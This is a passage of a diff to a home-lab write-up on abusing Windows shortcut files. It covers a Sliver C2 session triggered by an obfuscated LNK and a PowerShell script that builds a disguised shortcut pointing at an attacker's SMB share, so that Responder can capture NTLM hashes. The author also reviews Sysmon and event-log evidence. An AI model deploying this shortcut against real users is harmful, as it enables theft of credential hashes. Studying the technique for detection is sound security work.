@@ -97,4 +97,64 @@ After running, I double clicked on the `ObfuscatedPowerShell.lnk`:
 
 <img width="1001" height="166" alt="image" src="https://github.com/user-attachments/assets/18ad7374-d2b9-4623-a415-978822fd1cad" />
 
-As shown, my Sliver C2 session was initiated 
+As shown, my Sliver C2 session was initiated after clicking on the lnk file. As well as this, I can see the command being executed via PowerShell:
+
+<img width="753" height="282" alt="image" src="https://github.com/user-attachments/assets/7406b3f8-b384-4b89-9b00-56ee7937e947" />
+
+I can also see this command getting executed via PowerShell in Sysmon logs, showing the Base64 execution:
+
+<img width="796" height="342" alt="image" src="https://github.com/user-attachments/assets/bf3db413-acfb-4d5e-b4e4-89309099d8a6" />
+
+## Creating an LNK File NTLM Grabber
+
+Attackers can use LNK files to force authentication grab NTLM hashes!
+
+### Create the NTLM LNK File Generator
+
+I created a PowerShell script named `lnk-ntlm.ps1` and added the following script:
+
+```
+$obj = New-object -comobject wscript.shell
+$link = $obj.createshortcut("C:\Users\ltho\Desktop\ntlm.lnk")
+$link.targetpath = "\\10.2.10.116\NTLM.docx"
+$link.windowstyle = "1"
+$link.IconLocation = "C:\Windows\SysWOW64\OneDrive.ico"
+$link.Description = "NTLM Lnk File"
+$link.save()
+```
+
+Running this script created a shortcut, `ntlm.ink`.
+
+<img width="234" height="117" alt="image" src="https://github.com/user-attachments/assets/8b12b530-1f1c-4da3-b6d3-4386e1653647" />
+
+### Capturing NTLM Hashes
+
+On my Kali system, I installed `responder` onto my system. Once this was completed, I verified the download:
+
+<img width="631" height="340" alt="image" src="https://github.com/user-attachments/assets/d22cbf99-4833-412a-9776-ac90fac67b0b" />
+
+I started responder to start capturing NTLM hashes:
+
+<img width="487" height="333" alt="image" src="https://github.com/user-attachments/assets/18d74d1c-259b-4368-8180-ecf45ad1ac2a" />
+
+On my Windows VM, I clicked on `ntlm.lnk`, and was able to see captured NTLM hashes!
+
+<img width="1258" height="149" alt="image" src="https://github.com/user-attachments/assets/5054ca85-0418-4f07-8615-0261a88ce543" />
+
+Testing a user logon, I was able to capture another hash:
+
+<img width="735" height="216" alt="image" src="https://github.com/user-attachments/assets/464772f0-375a-44a1-89a5-f2f054d01bc5" />
+
+Looking into my Windows Event logs, I can see credential access:
+
+<img width="1024" height="557" alt="image" src="https://github.com/user-attachments/assets/7cd7b4d6-7248-4768-b332-ba6611f0430c" />
+
+<img width="1015" height="245" alt="image" src="https://github.com/user-attachments/assets/dc00ec86-9c84-4952-ba9a-bb80910253f0" />
+
+<img width="1092" height="147" alt="image" src="https://github.com/user-attachments/assets/0dc1bc87-89ad-41ca-8eb2-1da8556f9ac9" />
+
+**This concludes my work for this lab!**
+
+### Reflection
+
+This lab was fascinating to go through and I am incredibly glad everything went smoothly (knock on wood)! I learned a lot about .lnk files and how easily they can be taken advantage of. It was also really interesting to learn about command obfuscation via Base64-encoding, as I never realized this was a potential option for making threat execution more convoluted. In a real-world scenario, I believe that the utilization of a SIEM would support guidance in investigation and discovery of such threats, especially command execution.
